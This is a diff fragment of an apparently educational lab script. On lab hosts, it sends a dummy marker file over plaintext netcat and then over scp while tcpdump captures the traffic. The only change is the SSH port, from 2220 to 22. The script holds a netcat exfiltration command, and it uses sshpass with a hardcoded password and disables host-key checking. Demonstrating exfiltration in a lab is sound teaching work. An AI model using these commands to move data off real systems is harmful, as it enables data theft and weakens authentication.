@@ -25,12 +25,12 @@ echo "CNE417_EXFIL_MARKER lab evidence $(date -u)" > /tmp/exfil-marker.txt
 cat /tmp/exfil-marker.txt
 ( timeout 60 nc -lvnp 9001 > /tmp/exfil-received.txt & )
 sleep 3
-sshpass -p vagrant ssh -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null -p 2220 vagrant@10.10.10.20 'cat > /tmp/exfil-marker.txt' < /tmp/exfil-marker.txt
-sshpass -p vagrant ssh -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null -p 2220 vagrant@10.10.10.20 'nc 10.10.10.10 9001 < /tmp/exfil-marker.txt; ls -l /tmp/exfil-marker.txt'
+sshpass -p vagrant ssh -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null -p 22 vagrant@10.10.10.20 'cat > /tmp/exfil-marker.txt' < /tmp/exfil-marker.txt
+sshpass -p vagrant ssh -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null -p 22 vagrant@10.10.10.20 'nc 10.10.10.10 9001 < /tmp/exfil-marker.txt; ls -l /tmp/exfil-marker.txt'
 sleep 5
 echo "--- received on kali over netcat:"; cat /tmp/exfil-received.txt
 echo "--- the same file over scp (encrypted):"
-sshpass -p vagrant scp -O -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null -P 2220 vagrant@10.10.10.20:/tmp/exfil-marker.txt /tmp/exfil-received-scp.txt
+sshpass -p vagrant scp -O -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null -P 22 vagrant@10.10.10.20:/tmp/exfil-marker.txt /tmp/exfil-received-scp.txt
 cat /tmp/exfil-received-scp.txt
 echo "=== stop the capture ==="
 sudo pkill -INT tcpdump; sleep 4
